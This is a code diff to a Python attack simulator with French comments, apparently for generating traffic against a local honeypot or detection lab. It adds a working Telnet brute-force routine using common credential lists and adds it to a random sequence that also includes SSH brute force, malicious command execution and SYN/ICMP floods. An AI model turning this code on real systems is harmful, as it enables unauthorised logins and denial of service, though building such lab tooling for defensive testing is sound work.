@@ -5,11 +5,13 @@ import socket
 from datetime import datetime
 from scapy.all import IP, TCP, ICMP, UDP, sr1, send
 import sys
+import telnetlib
+
 
 # ============== CONFIGURATION ==============
 TARGET_IP = "127.0.0.1"
 TARGET_PORT = 2222
-
+TARGET_TELNET_PORT = 2223
 # Credentials communes pour bruteforce
 USERS = ["root", "admin", "user", "test", "oracle", "ubuntu", "pi", "postgres", "mysql2", "oracle2", "ubuntu2", "pi2", "postgres2", "mysql2"]
 PASSWORDS = ["123456", "password", "admin", "root", "letmein", "test", "qwerty", 
@@ -47,7 +49,9 @@ stats = {
     "commands_executed": 0,
     "scans_performed": 0,
     "dos_attacks": 0,
-    "total_attacks": 0
+    "total_attacks": 0,
+    "telnet_attempts": 0,
+    "telnet_success": 0
 }
 
 # ============== FONCTIONS D'ATTAQUE ==============
@@ -123,6 +127,58 @@ def ssh_bruteforce(num_attempts=30):
         except Exception as e:
             log(f"Erreur inattendue: {str(e)}", "FAIL")
         
+    return False
+
+def telnet_bruteforce(num_attempts=30):
+    """
+    Attaque par force brute Telnet
+    Simule un attaquant qui teste des credentials sur Telnet
+    """
+    log(f"Démarrage bruteforce Telnet ({num_attempts} tentatives)", "ATTACK")
+    
+    for i in range(num_attempts):
+        user = random.choice(USERS)
+        password = random.choice(PASSWORDS)
+        stats["telnet_attempts"] += 1
+        stats["bruteforce_attempts"] += 1
+        
+        try:
+            tn = telnetlib.Telnet(TARGET_IP, TARGET_TELNET_PORT, timeout=10)
+            
+            tn.read_until(b"login: ", timeout=5)
+            tn.write(user.encode('ascii') + b"\n")
+            
+            tn.read_until(b"assword: ", timeout=5)  # Fonctionne pour "Password:" et "password:"
+            tn.write(password.encode('ascii') + b"\n")
+            
+            time.sleep(1)
+            response = tn.read_very_eager().decode('ascii', errors='ignore')
+            
+            if any(prompt in response for prompt in ["$", "#", ">", "~$"]):
+                log(f"Telnet Bruteforce RÉUSSI: {user}:{password}", "SUCCESS")
+                stats["telnet_success"] += 1
+                stats["bruteforce_success"] += 1
+                tn.close()
+                return True
+            else:
+                log(f"Telnet Bruteforce échoué: {user}:{password}", "FAIL")
+                try:
+                    tn.close()
+                except:
+                    pass
+                
+        except socket.timeout:
+            log(f"Telnet timeout: {user}:{password}", "FAIL")
+        except ConnectionRefusedError:
+            log(f"Telnet connexion refusée (port {TARGET_TELNET_PORT} fermé?)", "FAIL")
+            break  # Pas la peine de continuer si le port est fermé
+        except EOFError:
+            log(f"Telnet connexion fermée: {user}:{password}", "FAIL")
+        except Exception as e:
+            log(f"Erreur Telnet: {str(e)}", "FAIL")
+        
+        time.sleep(random.uniform(0.3, 1))
+    
     return False
 
 
@@ -286,13 +342,14 @@ def random_attack_sequence():
     """
     attack_types = [
         ("bruteforce", ssh_bruteforce),
+        ("bruteforce_telnet", telnet_bruteforce),
         ("command_exec", execute_malicious_commands),
         ("syn_flood", lambda: tcp_syn_flood(5, 50)),
         ("icmp_flood", lambda: icmp_flood(3, 30)),
         ("connection_spam", lambda: connection_spam(15))
     ]
     
-    num_attacks = random.randint(2, 4)
+    num_attacks = random.randint(3, 5)
     selected_attacks = random.sample(attack_types, num_attacks)
     
     for attack_name, attack_func in selected_attacks:
